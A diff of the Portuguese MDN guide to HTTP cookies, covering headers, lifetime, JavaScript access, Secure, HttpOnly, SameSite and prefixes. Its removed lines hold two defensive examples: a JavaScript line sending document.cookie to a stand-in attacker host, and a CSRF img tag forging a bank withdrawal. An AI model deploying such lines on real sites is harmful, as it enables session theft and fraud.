@@ -1,203 +1,294 @@
 ---
-title: Cookies HTTP
+title: Usando cookies HTTP
 slug: Web/HTTP/Guides/Cookies
 original_slug: Web/HTTP/Cookies
+page-type: guide
+sidebar: http
+l10n:
+  sourceCommit: 0a0fab4b331a0bbe414933e9ca71568e5ff1dffa
 ---
 
-Um cookie HTTP (um cookie web ou cookie de navegador) é um pequeno fragmento de dados que um servidor envia para o navegador do usuário. O navegador pode armazenar estes dados e enviá-los de volta na próxima requisição para o mesmo servidor. Normalmente é utilizado para identificar se duas requisições vieram do mesmo navegador — ao manter um usuário logado, por exemplo. Ele guarda informações dinâmicas para o protocolo HTTP sem estado.
+Um **cookie** (também conhecido como cookie web ou cookie de navegador) é um pequeno fragmento de dados que um servidor envia para o navegador do usuário. O navegador pode armazenar cookies, criar novos, modificar os existentes e enviá-los de volta ao mesmo servidor nas requisições seguintes. Os cookies permitem que aplicações web armazenem uma quantidade limitada de dados e lembrem informações de estado; por padrão, o protocolo HTTP é [sem estado](/pt-BR/docs/Web/HTTP/Guides/Overview#http_não_tem_estado_mas_tem_sessões).
 
-Cookies são usados principalmente para três propósitos:
+Neste artigo, vamos explorar os principais usos dos cookies, explicar boas práticas para utilizá-los e analisar suas implicações para a privacidade e a segurança.
 
-- Gerenciamento de sessão
-  - : Logins, carrinhos de compra, placar de jogos ou qualquer outra atividade que deva ser guardada por um servidor.
-- Personalização
-  - : Preferências de usuário, temas e outras configurações.
-- Rastreamento
-  - : Registro e análise do comportamento de um usuário.
+## Para que os cookies são usados
 
-Os cookies eram usados para armazenamento geral no lado do cliente. Embora isso fosse aceitável quando eram a única forma de armazenar dados no cliente, atualmente é recomendável utilizar APIs de armazenamento mais modernas. Os cookies são enviados em todas as requisições, por isso podem prejudicar a performance (especialmente em conexões móveis). APIs modernas de armazenamento no cliente são [Web storage API](/pt-BR/docs/Web/API/Web_Storage_API) (`localStorage` e `sessionStorage`) e [IndexedDB](/pt-BR/docs/Web/API/IndexedDB_API).
+Normalmente, o servidor usa o conteúdo dos cookies HTTP para determinar se requisições diferentes vêm do mesmo navegador/usuário e, então, envia uma resposta personalizada ou genérica, conforme apropriado. A seguir, a descrição de um sistema básico de login de usuário:
 
-> [!NOTE]
-> Para visualizar os cookies armazenados (e outros armazenamentos que uma página web pode usar), pode-se habilitar o [Storage Inspector](https://firefox-source-docs.mozilla.org/devtools-user/storage_inspector/index.html) nas Ferramentas de Desenvolvimento e selecionar o item **Cookies** na árvore de armazenamento.
+1. O usuário envia suas credenciais de login ao servidor, por exemplo, por meio do envio de um formulário.
+2. Se as credenciais estiverem corretas, o servidor atualiza a interface para indicar que o usuário está logado e responde com um cookie contendo um ID de sessão, que registra no navegador o estado de login do usuário.
+3. Algum tempo depois, o usuário navega para outra página do mesmo site. O navegador envia o cookie com o ID de sessão junto com a requisição correspondente, indicando que ainda considera o usuário logado.
+4. O servidor verifica o ID de sessão e, se ele ainda for válido, envia ao usuário uma versão personalizada da nova página. Se não for válido, o ID de sessão é excluído e o usuário vê uma versão genérica da página (ou talvez uma mensagem de "acesso negado" pedindo que faça login novamente).
 
-## Criando cookies
+Os cookies são usados principalmente para três propósitos:
 
-Ao receber uma requisição HTTP, um servidor pode enviar um cabeçalho {{HTTPHeader("Set-Cookie")}} com a resposta. O cookie normalmente é armazenado pelo navegador, então o cookie é enviado com as requisições feitas para o mesmo servidor dentro do cabeçalho HTTP {{HTTPHeader("Cookie")}}. Uma data de expiração ou duração pode ser especificada, e após esta data o cookie não é mais enviado. Adicionalmente, restrições para um domínio específico e caminho podem ser configuradas, limitando para onde o cookie é enviado.
+- **Gerenciamento de sessão**: estado de login do usuário, conteúdo do carrinho de compras, pontuações de jogos ou quaisquer outros detalhes relacionados à sessão do usuário que o servidor precise lembrar.
+- **Personalização**: preferências do usuário, como idioma de exibição e tema da interface.
+- **Rastreamento**: registro e análise do comportamento do usuário.
 
-### Os cabeçalhos `Set-Cookie` e `Cookie`
+### Armazenamento de dados
 
-O cabeçalho HTTP de resposta {{HTTPHeader("Set-Cookie")}} envia cookies do servidor para o cliente. Um cookie simples é configurado da seguinte forma:
+No início da web, quando não havia outra opção, os cookies eram usados para armazenamento geral de dados no lado do cliente. Hoje, recomenda-se usar as APIs de armazenamento modernas, como a [API Web Storage](/pt-BR/docs/Web/API/Web_Storage_API) (`localStorage` e `sessionStorage`) e o [IndexedDB](/pt-BR/docs/Web/API/IndexedDB_API).
 
-```
-Set-Cookie: <cookie-name>=<cookie-value>
-```
+Elas foram projetadas pensando em armazenamento, nunca enviam dados ao servidor e não têm as outras desvantagens de usar cookies para essa finalidade:
 
-Este cabeçalho de servidor informa ao cliente para armazenar um cookie.
+- Os navegadores geralmente limitam o número máximo de cookies por domínio (varia conforme o navegador, geralmente na casa das centenas) e o tamanho máximo de cada cookie (normalmente 4 KB). As APIs de armazenamento podem guardar quantidades maiores de dados.
+- Os cookies são enviados em todas as requisições, o que pode prejudicar o desempenho (por exemplo, em conexões de dados móveis lentas), principalmente se houver muitos cookies definidos.
 
 > [!NOTE]
-> Eis as formas de utilização do cabeçalho `Set-Cookie` em várias aplicações de servidor: [PHP](https://secure.php.net/manual/en/function.setcookie.php), [Node.JS](https://nodejs.org/dist/latest-v8.x/docs/api/http.html#http_response_setheader_name_value), [Python](https://docs.python.org/3/library/http.cookies.html), [Ruby on Rails](http://api.rubyonrails.org/classes/ActionDispatch/Cookies.html)
+> Para ver os cookies armazenados (e outros dados de armazenamento usados por uma página web), você pode usar o [Inspetor de Armazenamento](https://firefox-source-docs.mozilla.org/devtools-user/storage_inspector/index.html) nas Ferramentas do Desenvolvedor do Firefox ou o [painel Application](https://developer.chrome.com/docs/devtools/progressive-web-apps) nas Ferramentas do Desenvolvedor do Chrome.
 
+## Criando, removendo e atualizando cookies
+
+Depois de receber uma requisição HTTP, o servidor pode enviar um ou mais cabeçalhos {{HTTPHeader("Set-Cookie")}} junto com a resposta, e cada um deles define um cookie separado. Um cookie é definido especificando um par nome-valor, assim:
+
+```http
+Set-Cookie: <nome-do-cookie>=<valor-do-cookie>
 ```
-HTTP/1.0 200 OK
-Content-type: text/html
-Set-Cookie: yummy_cookie=choco
+
+A resposta HTTP a seguir instrui o navegador que a recebe a armazenar dois cookies:
+
+```http
+HTTP/2.0 200 OK
+Content-Type: text/html
+Set-Cookie: yummy_cookie=chocolate
 Set-Cookie: tasty_cookie=strawberry
 
 [conteúdo da página]
 ```
 
-Agora, em qualquer requisição nova ao servidor, o navegador envia de volta todos os cookies previamente armazenados para o servidor utilizando o cabeçalho {{HTTPHeader("Cookie")}}.
-
-```
-GET /sample_page.html HTTP/1.1
-Host: www.example.org
-Cookie: yummy_cookie=choco; tasty_cookie=strawberry
-```
-
-### Cookies de sessão
-
-O cookie criado anteriormente é um _cookie de sessão_: ele é apagado quando o cliente fecha a sessão, pois não foi específicada uma diretiva `Expires` ou `Max-Age`. Entretanto, navegadores web podem usar **restauração de sessão**, o que torna quase todos cookies de sessão permanentes, como se o navegador nunca tivesse sido fechado.
-
-### Cookies permanentes
-
-Ao invés de expirar quando o cliente fecha, _cookies permanentes_ expiram em uma data específica (`Expires`) ou depois de um período específico de tempo (`Max-Age`).
-
-```
-Set-Cookie: id=a3fWa; Expires=Wed, 21 Oct 2015 07:28:00 GMT;
-```
-
 > [!NOTE]
-> Quando uma data de expiração é configurada, o tempo e a data são relativas ao cliente no qual o cookie está configurado, não ao servidor.
+> Veja como usar o cabeçalho `Set-Cookie` em várias linguagens/frameworks de servidor: [PHP](https://www.php.net/manual/en/function.setcookie.php), [Node.js](https://nodejs.org/docs/latest-v19.x/api/http.html#responsesetheadername-value), [Python](https://docs.python.org/3/library/http.cookies.html), [Ruby on Rails](https://api.rubyonrails.org/classes/ActionDispatch/Cookies.html).
 
-### Cookies `Secure` e `HttpOnly`
+Quando uma nova requisição é feita, o navegador geralmente envia de volta ao servidor, dentro de um cabeçalho HTTP {{HTTPHeader("Cookie")}}, os cookies armazenados anteriormente para o domínio atual:
 
-Um cookie seguro só é enviado ao servidor com uma requisição criptografada sobre um protocolo HTTPS. Mesmo com a diretiva `Secure`, informações confidenciais _nunca_ devem ser guardadas em cookies, pois são intrinsecamente inseguros e esta diretiva não oferece proteção real. Iniciando com o Chrome 52 e o Firefox 52, sites inseguros (`http:`) não podem mais configurar cookies com a diretiva `Secure`.
-
-Para se prevenir de ataques _cross-site scripting_ ({{Glossary("XSS")}}), os cookies `HttpOnly` são inacessíveis para a API JavaScript {{domxref("Document.cookie")}}; eles são enviados só para o servidor. Por exemplo, cookies que persistem sessões de servidor não precisam estar disponíves para o JavaScript, e portanto a diretiva `HttpOnly` deve ser configurada.
-
-```
-Set-Cookie: id=a3fWa; Expires=Wed, 21 Oct 2015 07:28:00 GMT; Secure; HttpOnly
+```http
+GET /sample_page.html HTTP/2.0
+Host: www.example.org
+Cookie: yummy_cookie=chocolate; tasty_cookie=strawberry
 ```
 
-### Escopo dos cookies
+### Remoção: definindo o tempo de vida de um cookie
 
-As diretivas `Domain` e `Path` definem o _escopo_ de um cookie: para quais URLs os cookies devem ser enviados.
+Você pode especificar uma data de expiração ou um período após o qual o cookie deve ser excluído e deixar de ser enviado. Dependendo dos atributos definidos no cabeçalho {{HTTPHeader("Set-Cookie")}} quando os cookies são criados, eles podem ser cookies _permanentes_ ou _de sessão_:
 
-A diretiva `Domain` especifica os hosts permitidos de receber o cookie. Se não é especificada, o seu valor padrão é o [host da localização do documento atual](/pt-BR/docs/Web/API/Document/location), **excluindo subdomínios**. Se a diretiva `Domain` _é_ especificada, então os subdomínios são também incluídos.
+- Cookies permanentes são excluídos após a data especificada no atributo `Expires`:
 
-Por exemplo, se `Domain=mozilla.org` é configurado, então os cookies são incluídos em subdomínios como `developer.mozilla.org`.
+  ```http
+  Set-Cookie: id=a3fWa; Expires=Thu, 31 Oct 2021 07:28:00 GMT;
+  ```
 
-A diretiva `Path` indica o caminho da URL que deve existir na URL requisitada para que o cabeçalho `Cookie` seja enviado. O caractere %x2F ("/") é considerado um separador de diretórios, e os subdiretórios também seguem essa regra.
+  ou após o período especificado no atributo `Max-Age`:
 
-Por exemplo, se `Path=/docs` é configurado, estes caminhos coincidem:
+  ```http
+  Set-Cookie: id=a3fWa; Max-Age=2592000
+  ```
 
-- `/docs`
-- `/docs/Web/`
-- `/docs/Web/HTTP`
+  > [!NOTE]
+  > `Expires` está disponível há mais tempo que `Max-Age`; no entanto, `Max-Age` é menos propenso a erros e tem precedência quando ambos são definidos. A razão é que, quando você define uma data e hora em `Expires`, elas são relativas ao cliente em que o cookie está sendo definido. Se o servidor estiver configurado com um horário diferente, isso pode causar erros.
 
-### Cookies `SameSite` {{experimental_inline}}
+- Cookies _de sessão_ — cookies sem o atributo `Max-Age` nem `Expires` — são excluídos quando a sessão atual termina. O navegador define quando a "sessão atual" termina, e alguns navegadores usam a _restauração de sessão_ ao reiniciar. Isso pode fazer com que os cookies de sessão durem indefinidamente.
 
-Cookies `SameSite` permitem que servidores exijam que um cookie não deve ser enviado com requisições entre sites, o que pode proteger contra ataques de requisição forjada entre sites ({{Glossary("CSRF")}}).
+  > [!NOTE]
+  > Se o seu site autentica usuários, ele deve regenerar e reenviar os cookies de sessão, mesmo os que já existem, sempre que um usuário se autenticar. Essa abordagem ajuda a evitar ataques de [fixação de sessão](https://community.owasp.org/attacks/Session_fixation), nos quais um terceiro pode reutilizar a sessão de um usuário.
 
-Cookies `SameSite` são relativamente novos, mas tem suporte nos principais browsers do mercado.
+Para remover um cookie imediatamente, defina o cookie novamente com o mesmo nome, caminho e domínio (se especificado) e coloque o atributo `Expires` em uma data no passado ou o atributo `Max-Age` em `0` ou em um valor negativo. Isso instrui o navegador a excluir o cookie imediatamente. Por exemplo:
 
-Veja um exemplo:
-
+```http
+Set-Cookie: id=a3fWa; Max-Age=0
 ```
-Set-Cookie: key=value; SameSite=Strict
+
+Você também pode apagar todos os cookies associados a um domínio registrável usando o cabeçalho de resposta {{httpheader("Clear-Site-Data")}}.
+Por exemplo, o cabeçalho a seguir, enviado de `https://foo.example.com/`, apagaria todos os cookies enviados por `example.com` e por todos os seus subdomínios, como `all.bar.example.com`.
+
+```http
+Clear-Site-Data: "cookies"
 ```
 
-O atributo SameSite pode receber um ou dois valores (case-insensitive):
+Existem técnicas projetadas para recriar cookies depois que eles são excluídos. Elas são conhecidas como cookies "zumbi". Essas técnicas violam os princípios de [privacidade](#privacidade_e_rastreamento) e de controle do usuário, podem violar as [regulamentações de privacidade de dados](#regulamentações_relacionadas_a_cookies) e podem sujeitar a responsabilização legal o site que as utilizar.
 
-- `None`
-  - : O navegador irá enviar os cookies tanto para as requisições _cross-site_ quanto _same-site_.
-- `Strict`
-  - : Se o cookie same-site possuir este atributo, o navegador enviará cookies apenas se a requisição for enviada do website que configurou este cookie, Se a requisição tem origem em outra URL, nenhum cookie com o atributo `Strict` será incluído.
-- `Lax`
-  - : Se o atributo receber o valor Lax, os cookies same-site ficarão retidos nas sub-requisições entre sites, como chamadas para carregar imagens ou frames, e também quando o usuário navegar para o URL de um site externo através de métodos "seguros" (ex.: [GET](/pt-BR/docs/Web/HTTP/Reference/Methods/GET) ou [HEAD](/pt-BR/docs/Web/HTTP/Reference/Methods/GET)) como cliques em links, mas não serão enviados em requisições "não seguras" como [POST](/pt-BR/docs/Web/HTTP/Reference/Methods/POST).
+### Atualizando valores de cookies
 
-Se a flag não estiver setada, o atributo recebe o valor `Lax` por padrão.
+Para atualizar um cookie via HTTP, o servidor pode enviar um cabeçalho {{HTTPHeader("Set-Cookie")}} com o nome do cookie existente e um novo valor. Por exemplo:
 
-### Acesso via JavaScript usando `Document.cookie`
+```http
+Set-Cookie: id=new-value
+```
 
-Novos cookies podem ser também criados via JavaScript usando a propriedade {{domxref("Document.cookie")}} e, se a diretiva `HttpOnly` não está configurada, os cookies existentes podem ser acessados pelo JavaScript também.
+Há vários motivos para fazer isso, por exemplo, se o usuário atualizou suas preferências e a aplicação quer refletir as mudanças nos dados do lado do cliente (você também poderia fazer isso com um mecanismo de armazenamento no cliente, como o [Web Storage](/pt-BR/docs/Web/API/Web_Storage_API)).
+
+#### Atualizando cookies via JavaScript
+
+No navegador, você pode criar novos cookies via JavaScript usando a propriedade {{domxref("Document.cookie")}} ou a [API Cookie Store](/pt-BR/docs/Web/API/Cookie_Store_API), que é assíncrona. Note que todos os exemplos abaixo usam `Document.cookie`, por ser a opção mais amplamente suportada e estabelecida.
 
 ```js
-document.cookie = "yummy_cookie=choco";
+document.cookie = "yummy_cookie=chocolate";
 document.cookie = "tasty_cookie=strawberry";
-console.log(document.cookie);
-// logs "yummy_cookie=choco; tasty_cookie=strawberry"
 ```
 
-Consulte as questões de segurança na seção [Segurança](#Security) a seguir. Os cookies disponíveis ao JavaScript podem ser roubados usando XSS.
+Você também pode acessar os cookies existentes e definir novos valores para eles:
+
+```js
+console.log(document.cookie);
+// exibe "yummy_cookie=chocolate; tasty_cookie=strawberry"
+
+document.cookie = "yummy_cookie=blueberry";
+
+console.log(document.cookie);
+// exibe "tasty_cookie=strawberry; yummy_cookie=blueberry"
+```
+
+Por motivos de segurança, não é possível alterar valores de cookies enviando diretamente um cabeçalho `Cookie` atualizado ao iniciar uma requisição, por exemplo, via {{domxref("Window/fetch", "fetch()")}} ou {{domxref("XMLHttpRequest")}}.
+
+Há bons motivos para não permitir que o JavaScript modifique cookies. Você pode impedir que o JavaScript acesse um cookie especificando o atributo `HttpOnly` (veja a referência de [`Set-Cookie`](/pt-BR/docs/Web/HTTP/Reference/Headers/Set-Cookie)) durante sua criação. Veja a seção [Segurança](#segurança) para mais detalhes.
 
 ## Segurança
 
+Quando você armazena informações em cookies, por padrão todos os valores são visíveis para o usuário final e podem ser alterados por ele. Você certamente não quer que seus cookies sejam usados de forma indevida — por exemplo, acessados ou modificados por agentes mal-intencionados, ou enviados a domínios aos quais não deveriam ser enviados. As consequências possíveis variam de incômodas — aplicações que não funcionam ou que se comportam de maneira estranha — a catastróficas. Um criminoso pode, por exemplo, roubar um ID de sessão e usá-lo para definir um cookie que faça parecer que ele está logado como outra pessoa, assumindo o controle de sua conta bancária ou de e-commerce.
+
+Você pode proteger seus cookies de várias maneiras, que são apresentadas nesta seção.
+
+### Bloqueie o acesso aos seus cookies
+
+Você pode garantir que os cookies sejam enviados com segurança e que não sejam acessados por partes ou scripts não pretendidos de duas formas: com o atributo `Secure` e com o atributo `HttpOnly`:
+
+```http
+Set-Cookie: id=a3fWa; Expires=Thu, 21 Oct 2021 07:28:00 GMT; Secure; HttpOnly
+```
+
+- Um cookie com o atributo `Secure` só é enviado ao servidor em uma requisição criptografada pelo protocolo HTTPS. Ele nunca é enviado por HTTP sem proteção (exceto em localhost, embora essa exceção não seja suportada pelo Safari), o que significa que atacantes do tipo [_manipulator in the middle_ (MITM)](/pt-BR/docs/Web/Security/Attacks/MITM) não conseguem acessá-lo com facilidade. Sites inseguros (com `http:` na URL) não podem definir cookies com o atributo `Secure`. No entanto, não presuma que `Secure` impede todo acesso a informações sensíveis nos cookies. Por exemplo, alguém com acesso ao disco rígido do cliente (ou ao JavaScript, se o atributo `HttpOnly` não estiver definido) pode ler e modificar as informações.
+
+- Um cookie com o atributo `HttpOnly` não pode ser acessado pelo JavaScript, por exemplo, usando {{domxref("Document.cookie")}}; ele só pode ser acessado quando chega ao servidor. Cookies que mantêm sessões de usuário, por exemplo, devem ter o atributo `HttpOnly` definido — seria realmente inseguro disponibilizá-los ao JavaScript. Essa precaução ajuda a mitigar ataques de _cross-site scripting_ ([XSS](/pt-BR/docs/Web/Security/Attacks/XSS)).
+
 > [!NOTE]
-> Informações confidenciais ou restritas nunca devem ser transmitidas via cookies HTTP, já que todo o mecanismo é intrinsecamente inseguro.
+> Dependendo da aplicação, você pode preferir usar um identificador opaco que o servidor consulta, em vez de armazenar informações sensíveis diretamente em cookies, ou investigar mecanismos alternativos de autenticação/confidencialidade, como [JSON Web Tokens](https://www.jwt.io/).
 
-### Sequestro de sessões e XSS
+### Defina para onde os cookies são enviados
 
-Os cookies geralmente são usados em aplicações web para identificar um usuário e sua sessão autenticada, portanto roubar um cookie pode levar ao sequestro da sessão do usuário autenticado. As formas mais comuns de roubar cookies incluem Engenharia Social ou exploração de uma vulnerabilidade {{Glossary("XSS")}} em uma aplicação.
+Os atributos `Domain` e `Path` definem o _escopo_ de um cookie: para quais URLs os cookies são enviados.
 
-```js
-new Image().src =
-  "http://www.evil-domain.com/steal-cookie.php?cookie=" + document.cookie;
-```
+- O atributo `Domain` especifica qual servidor pode receber o cookie. Se especificado, os cookies ficam disponíveis no servidor indicado e em seus subdomínios. Por exemplo, se você definir `Domain=mozilla.org` a partir de `mozilla.org`, os cookies ficam disponíveis nesse domínio e em subdomínios como `developer.mozilla.org`.
 
-O atributo `HttpOnly` do cookie pode ajudar a minimizar este ataque ao prevenir o acesso ao valor do cookie usando JavaScript.
+  ```http
+  Set-Cookie: id=a3fWa; Expires=Thu, 21 Oct 2021 07:28:00 GMT; Secure; HttpOnly; Domain=mozilla.org
+  ```
 
-### Requisição forjada entre sites (CSRF)
+  Se o cabeçalho `Set-Cookie` não especificar o atributo `Domain`, os cookies ficam disponíveis no servidor que os define, _mas não em seus subdomínios_. Portanto, especificar `Domain` é menos restritivo do que omiti-lo.
+  Note que um servidor só pode definir o atributo `Domain` como o seu próprio domínio ou um domínio pai, nunca como um subdomínio ou outro domínio qualquer.
+  Assim, por exemplo, um servidor com o domínio `foo.example.com` pode definir o atributo como `example.com` ou `foo.example.com`, mas não como `bar.foo.example.com` nem `elsewhere.com` (os cookies ainda seriam _enviados_ para subdomínios como `bar.foo.example.com`, porém).
+  Veja [Domínios inválidos](/pt-BR/docs/Web/HTTP/Reference/Headers/Set-Cookie#domínios_inválidos) para mais detalhes.
 
-[A Wikipedia](https://en.wikipedia.org/wiki/HTTP_cookie#Cross-site_request_forgery) menciona um bom exemplo de {{Glossary("CSRF")}}. Nesta situação, alguém inclui uma imagem que não é realmente uma imagem, como por exemplo em um chat ou fórum sem filtro, mas sim uma requisição para o servidor de um banco para sacar dinheiro:
+- O atributo `Path` indica um caminho de URL que deve existir na URL requisitada para que o cabeçalho `Cookie` seja enviado. Por exemplo:
 
-```html
-<img
-  src="http://bank.example.com/withdraw?account=bob&amount=1000000&for=mallory" />
-```
+  ```http
+  Set-Cookie: id=a3fWa; Expires=Thu, 21 Oct 2021 07:28:00 GMT; Secure; HttpOnly; Path=/docs
+  ```
 
-Agora, se você estiver logado na sua conta no banco e seus cookies ainda são válidos, e não há mais nenhuma validação, você vai transferir o dinheiro assim que carregar o código HTML que contém a imagem. Existem algumas técnicas que são usadas para evitar ataques deste tipo:
+  O caractere `%x2F` ("/") é considerado um separador de diretórios, e os subdiretórios também correspondem. Por exemplo, se você definir `Path=/docs`, estes caminhos de requisição correspondem:
+  - `/docs`
+  - `/docs/`
+  - `/docs/Web/`
+  - `/docs/Web/HTTP`
 
-- Assim como {{Glossary("XSS")}}, filtrar entradas de usuário é importante.
-- Sempre deve haver uma confirmação antes de qualquer ação restrita.
-- Cookies usados para ações confidenciais sempre devem ter um tempo de vida restrito.
-- Para mais dicas de proteção, consulte o [OWASP CSRF prevention cheat sheet](<https://www.owasp.org/index.php/Cross-Site_Request_Forgery_(CSRF)_Prevention_Cheat_Sheet>).
+  Mas estes caminhos de requisição não correspondem:
+  - `/`
+  - `/docsets`
+  - `/fr/docs`
 
-## Rastreamento e privacidade
+  > [!NOTE]
+  > O atributo `path` permite controlar quais cookies o navegador envia com base nas diferentes partes de um site.
+  > Ele não se destina a ser uma medida de segurança e [não protege](/pt-BR/docs/Web/API/Document/cookie#security) contra a leitura não autorizada do cookie a partir de outro caminho.
 
-### Cookies de terceiros
+### Controlando cookies de terceiros com `SameSite`
 
-Os cookies têm um domínio associado. Se este domínio é o mesmo do domínio da página atual, diz-se que os cookies são _diretos_. Se o domínio é diferente, diz-se que os cookies são _de terceiros_. Enquanto cookies diretos só são enviados para o servidor que os configura, uma página web pode conter imagens ou outros componentes guardados em servidores de outros domínios, como por exemplo propagandas. Os cookies enviados por estes componentes de terceiros são chamadas de cookies de terceiros e são principalmente usados para propaganda e rastreamento pela web. Veja por exemplo os [tipos de cookies usados pela Google](https://www.google.com/policies/technologies/types/). Muitos navegadores permitem cookies de terceiros por padrão, mas há complementos que permitem bloqueá-los, como por exemplo o [Privacy Badger](https://addons.mozilla.org/pt-BR/firefox/addon/privacy-badger-firefox/) da [EFF](https://www.eff.org/).
+O atributo `SameSite` (veja a referência de [`Set-Cookie`](/pt-BR/docs/Web/HTTP/Reference/Headers/Set-Cookie)) permite que os servidores especifiquem se/quando os cookies são enviados em requisições entre sites (_cross-site_), ou seja, [cookies de terceiros](/pt-BR/docs/Web/Privacy/Guides/Third-party_cookies). Requisições entre sites são aquelas em que o {{Glossary("Site", "site")}} (o domínio registrável) e/ou o esquema (http ou https) não correspondem ao site que o usuário está visitando no momento. Isso inclui requisições enviadas quando links em outros sites são clicados para navegar até o seu site, e qualquer requisição enviada por conteúdo de terceiros incorporado.
 
-Se você não informa que usa cookies de terceiros, a confiança dos usuários pode ficar abalada caso descubram o uso deste tipo de cookie. Uma informação clara, com por exemplo uma política de privacidade, tende a eliminar qualquer efeito negativo da descoberta dos cookies. Alguns países têm uma legislação sobre cookies. Consulte a [declaração de cookies](https://wikimediafoundation.org/wiki/Cookie_statement) da Fundação Wikimedia, por exemplo.
+O `SameSite` ajuda a evitar o vazamento de informações, preservando a [privacidade](#privacidade_e_rastreamento) do usuário e oferecendo alguma proteção contra ataques de {{Glossary("CSRF", "falsificação de requisição entre sites")}}. Ele aceita três valores possíveis: `Strict`, `Lax` e `None`:
 
-### Cabeçalho Do-Not-Track
+- `Strict` faz o navegador enviar o cookie apenas em resposta a requisições originadas do site de origem do cookie. Deve ser usado quando você tem cookies ligados a funcionalidades que sempre ficam atrás de uma navegação inicial, como autenticação ou armazenamento das informações do carrinho de compras.
 
-Não há requisitos legais ou tecnológicos para seu uso, mas o cabeçalho {{HTTPHeader("DNT")}} pode ser usado para avisar que uma aplicação web deve desabilitar seu rastreamento ou rastreamento de usuários entre sites para um usuário específico. Consulte o cabeçalho {{HTTPHeader("DNT")}} para mais informações.
+  ```http
+  Set-Cookie: cart=110045_77895_53420; SameSite=Strict
+  ```
 
-### Diretivas da UE para cookies
+  > [!NOTE]
+  > Cookies usados para informações sensíveis também devem ter um [tempo de vida](#remoção_definindo_o_tempo_de_vida_de_um_cookie) curto.
 
-Os requisitos para cookies na UE (União Europeia) estão definidos na [Diretriz 2009/136/EC](http://eur-lex.europa.eu/legal-content/EN/TXT/?uri=CELEX:32009L0136) do Parlamento Europeu e entraram em vigor em 25 de maio de 2011. Uma diretriz não é lei por si só, mas um requisito para os estados membros da UE para aprovar leis que contemplem os requisitos da diretriz. Essas leis podem variar de país para país.
+- `Lax` é semelhante, exceto que o navegador também envia o cookie quando o usuário _navega_ até o site de origem do cookie (mesmo que venha de outro site). Isso é útil para cookies que afetam a exibição de um site — por exemplo, você pode ter informações de produtos de um parceiro junto com um link de afiliado no seu site. Quando esse link é seguido até o site do parceiro, ele pode querer definir um cookie indicando que o link de afiliado foi seguido, o que exibe um banner de recompensa e dá um desconto se o produto for comprado.
 
-Resumindo, a diretriz da UE significa que antes que alguém armazene ou recupere qualquer informação de um computador, celular ou outro equipamento, o usuário deve dar permissão para isso. Muitos websites colocaram anúncios (conhecidos como _anúncios de cookies_) desde então para informar os usuários sobre o uso dos cookies.
+  ```http
+  Set-Cookie: affiliate=e4rt45dw; SameSite=Lax
+  ```
 
-Para mais informações, consulte [esta seção da Wikipedia](https://en.wikipedia.org/wiki/HTTP_cookie#EU_cookie_directive) e leis federais para informações atualizadas e precisas.
+- `None` especifica que os cookies são enviados tanto em requisições do próprio site quanto em requisições entre sites. Isso é útil se você quiser enviar cookies junto com requisições feitas a partir de conteúdo de terceiros incorporado em outros sites, por exemplo, provedores de publicidade ou de análise de dados. Note que, se `SameSite=None` for definido, o atributo `Secure` também deve ser definido — `SameSite=None` exige um _contexto seguro_.
 
-### Cookies zumbi e Evercookies
+  ```http
+  Set-Cookie: widget_session=7yjgj57e4n3d; SameSite=None; Secure; HttpOnly
+  ```
 
-Uma abordagem mais radical aos cookies são os cookies zumbi ou _Evercookies_, que são recriados quando apagados e intencionalmente difíceis de apagar por completo. Eles usam a [API Web storage](/pt-BR/docs/Web/API/Web_Storage_API), Objetos Flash Local Shared e outras técnicas para se recriarem sempre que a ausência do cookie é detectada.
+Se nenhum atributo `SameSite` for definido, alguns navegadores tratam o cookie como `Lax` por padrão.
 
-- [Evercookie por Samy Kamkar](https://github.com/samyk/evercookie)
-- [Cookies zumbi na Wikipedia](https://en.wikipedia.org/wiki/Zombie_cookie)
+### Prefixos de cookies
+
+Pelo próprio design do mecanismo de cookies, um servidor não consegue confirmar que um cookie foi definido a partir de uma origem segura nem sequer saber _onde_ um cookie foi originalmente definido.
+
+Uma aplicação em um subdomínio pode definir um cookie com o atributo `Domain`, o que dá acesso a esse cookie em todos os outros subdomínios. Esse mecanismo pode ser abusado em um ataque de [fixação de sessão](https://community.owasp.org/attacks/Session_fixation).
+
+Como [medida de defesa em profundidade](<https://en.wikipedia.org/wiki/Defense_in_depth_(computing)>), você pode usar _prefixos de cookies_ para impor restrições específicas aos atributos de um cookie em agentes de usuário que os suportem. Todos os prefixos de cookies começam com um sublinhado duplo (`__`) e terminam com um hífen (`-`). Há quatro prefixos disponíveis:
+
+- **`__Secure-`**: cookies com nomes que começam com `__Secure-` devem ser definidos com o atributo `Secure` por uma página segura (HTTPS).
+- **`__Host-`**: cookies com nomes que começam com `__Host-` devem ser definidos com o atributo `Secure` por uma página segura (HTTPS). Além disso, não podem ter o atributo `Domain` especificado, e o atributo `Path` deve ser definido como `/`. Isso garante que esses cookies sejam enviados apenas ao host que os definiu, e não a qualquer outro host do domínio. Também garante que eles sejam definidos para o host inteiro e não possam ser sobrescritos em nenhum caminho desse host. Essa combinação resulta em um cookie que chega o mais perto possível de tratar a origem como um limite de segurança.
+- **`__Http-`**: cookies com nomes que começam com `__Http-` devem ser definidos com a flag `Secure` por uma página segura (HTTPS) e, além disso, devem ter o atributo `HttpOnly` definido, para provar que foram definidos por meio do cabeçalho `Set-Cookie` (eles não podem ser definidos nem modificados por recursos do JavaScript como {{domxref("Document.cookie")}} ou a [API Cookie Store](/pt-BR/docs/Web/API/Cookie_Store_API)).
+- **`__Host-Http-`**: cookies com nomes que começam com `__Host-Http-` devem ser definidos com a flag `Secure` por uma página segura (HTTPS) e devem ter o atributo `HttpOnly` definido, para provar que foram definidos por meio do cabeçalho `Set-Cookie`. Além disso, também têm as mesmas restrições dos cookies com prefixo `__Host-`. Essa combinação resulta em um cookie que chega o mais perto possível de tratar a origem como um limite de segurança e, ao mesmo tempo, garante que desenvolvedores e operadores de servidores saibam que seu escopo se limita a requisições HTTP.
+
+O navegador rejeita cookies com esses prefixos que não cumpram suas restrições. Como o servidor da aplicação só verifica um nome de cookie específico ao determinar se o usuário está autenticado ou se um token CSRF está correto, isso funciona, na prática, como uma medida de defesa contra a [fixação de sessão](https://community.owasp.org/attacks/Session_fixation).
+
+> [!NOTE]
+> No servidor, a aplicação web _deve_ verificar o nome completo do cookie, incluindo o prefixo. Os agentes de usuário _não_ removem o prefixo do cookie antes de enviá-lo no cabeçalho {{HTTPHeader("Cookie")}} da requisição.
+
+Para mais informações sobre os prefixos de cookies e o estado atual do suporte nos navegadores, veja a seção [Prefixo do cookie](/pt-BR/docs/Web/HTTP/Reference/Headers/Set-Cookie#prefixo_do_cookie) do artigo de referência do `Set-Cookie`.
+
+## Privacidade e rastreamento
+
